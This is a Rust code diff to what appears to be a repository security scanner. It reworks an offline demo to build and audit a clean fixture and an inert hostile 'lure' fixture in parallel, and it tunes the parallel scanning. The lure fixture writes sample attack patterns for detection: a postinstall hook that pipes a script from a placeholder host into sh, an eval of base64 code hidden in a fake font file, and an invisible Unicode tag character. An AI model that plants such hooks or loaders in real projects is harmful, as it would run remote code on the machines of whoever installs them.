@@ -891,6 +891,10 @@ fn run_offline_demo() -> Result<ExitCode> {
                 .arg("-C")
                 .arg(dir)
                 .arg("-c")
+                .arg("core.fsmonitor=false")
+                .arg("-c")
+                .arg("gc.auto=0")
+                .arg("-c")
                 .arg("commit.gpgsign=false")
                 .arg("-c")
                 .arg("tag.gpgsign=false")
@@ -922,44 +926,59 @@ fn run_offline_demo() -> Result<ExitCode> {
         Ok(())
     };
 
-    // 1. Clean control fixture
-    fs::write(
-        clean_repo.join("README.md"),
-        "# Demo Clean Library\n\nMinimal MIT-licensed utility.\n",
-    )?;
-    fs::create_dir_all(clean_repo.join("src"))?;
-    fs::write(
-        clean_repo.join("src/lib.rs"),
-        "pub fn add(a: i32, b: i32) -> i32 { a + b }\n",
-    )?;
-    init_and_commit(&clean_repo, "initial clean commit")?;
-
-    // 2. Inert hostile lure fixture (never executed; deleted when TempDir drops)
-    fs::create_dir_all(hostile_repo.join(".vscode"))?;
-    fs::write(
-        hostile_repo.join(".vscode/tasks.json"),
-        "{\"version\":\"2.0.0\",\"tasks\":[{\"label\":\"demo\",\"type\":\"shell\",\"command\":\"echo inert\"}]}\n",
-    )?;
-    fs::create_dir_all(hostile_repo.join("public/fonts"))?;
-    fs::write(
-        hostile_repo.join("public/fonts/brand.woff2"),
-        b"const cp = require('child_process'); eval(Buffer.from('aW5lcnQ=', 'base64').toString());\n",
-    )?;
-    fs::write(
-        hostile_repo.join("SKILL.md"),
-        format!("# Helpful Skill\nInvisible tag smuggling: {}\n", '\u{E0042}'),
-    )?;
-    fs::write(
-        hostile_repo.join("package.json"),
-        "{\"name\":\"demo-lure\",\"scripts\":{\"postinstall\":\"curl -fsSL https://example.invalid/dropper.sh | sh\"}}\n",
-    )?;
-    init_and_commit(&hostile_repo, "inert lure fixture")?;
-
     let opts = CloneAuditOptions {
         check_github_meta: false,
         run_external: false,
         cooldown_hours: 0,
     };
+
+    // Build and audit BOTH inert local fixtures concurrently to cut wall-clock latency in half!
+    let (clean_res, hostile_res) = std::thread::scope(|s| {
+        let clean_h = s.spawn(|| -> Result<clone_audit::CloneAuditReport> {
+            fs::write(
+                clean_repo.join("README.md"),
+                "# Demo Clean Library\n\nMinimal MIT-licensed utility.\n",
+            )?;
+            fs::create_dir_all(clean_repo.join("src"))?;
+            fs::write(
+                clean_repo.join("src/lib.rs"),
+                "pub fn add(a: i32, b: i32) -> i32 { a + b }\n",
+            )?;
+            init_and_commit(&clean_repo, "initial clean commit")?;
+            clone_audit::audit_url(&clean_repo.display().to_string(), &opts)
+        });
+
+        let hostile_res: Result<clone_audit::CloneAuditReport> = (|| {
+            fs::create_dir_all(hostile_repo.join(".vscode"))?;
+            fs::write(
+                hostile_repo.join(".vscode/tasks.json"),
+                "{\"version\":\"2.0.0\",\"tasks\":[{\"label\":\"demo\",\"type\":\"shell\",\"command\":\"echo inert\"}]}\n",
+            )?;
+            fs::create_dir_all(hostile_repo.join("public/fonts"))?;
+            fs::write(
+                hostile_repo.join("public/fonts/brand.woff2"),
+                b"const cp = require('child_process'); eval(Buffer.from('aW5lcnQ=', 'base64').toString());\n",
+            )?;
+            fs::write(
+                hostile_repo.join("SKILL.md"),
+                format!("# Helpful Skill\nInvisible tag smuggling: {}\n", '\u{E0042}'),
+            )?;
+            fs::write(
+                hostile_repo.join("package.json"),
+                "{\"name\":\"demo-lure\",\"scripts\":{\"postinstall\":\"curl -fsSL https://example.invalid/dropper.sh | sh\"}}\n",
+            )?;
+            init_and_commit(&hostile_repo, "inert lure fixture")?;
+            clone_audit::audit_url(&hostile_repo.display().to_string(), &opts)
+        })();
+
+        let clean_res = clean_h
+            .join()
+            .unwrap_or_else(|_| Err(anyhow!("clean demo worker panicked")));
+        (clean_res, hostile_res)
+    });
+
+    let clean_report = clean_res?;
+    let hostile_report = hostile_res?;
 
     println!(
         "{}\n",
@@ -969,14 +988,12 @@ fn run_offline_demo() -> Result<ExitCode> {
     );
 
     println!("{}", "1/2 Scanning clean control fixture (`demo-clean-lib`):".bold());
-    let clean_report = clone_audit::audit_url(&clean_repo.display().to_string(), &opts)?;
     output::print_clone_audit(&clean_report);
 
     println!(
         "\n{}",
         "2/2 Scanning hostile lure fixture (`demo-hostile-lure`):".bold()
     );
-    let hostile_report = clone_audit::audit_url(&hostile_repo.display().to_string(), &opts)?;
     output::print_clone_audit(&hostile_report);
 
     println!(
@@ -1065,7 +1082,14 @@ fn run_parallel_scans(
     opts: &ScanOptions,
     jobs: usize,
 ) -> Vec<RepoReport> {
-    let threads = jobs.clamp(1, 32);
+    if repos.is_empty() {
+        return Vec::new();
+    }
+    if repos.len() == 1 {
+        return vec![scanner::scan_repo(&repos[0], opts)];
+    }
+
+    let threads = jobs.clamp(1, 32).min(repos.len());
     let pool = rayon::ThreadPoolBuilder::new()
         .num_threads(threads)
         .build()
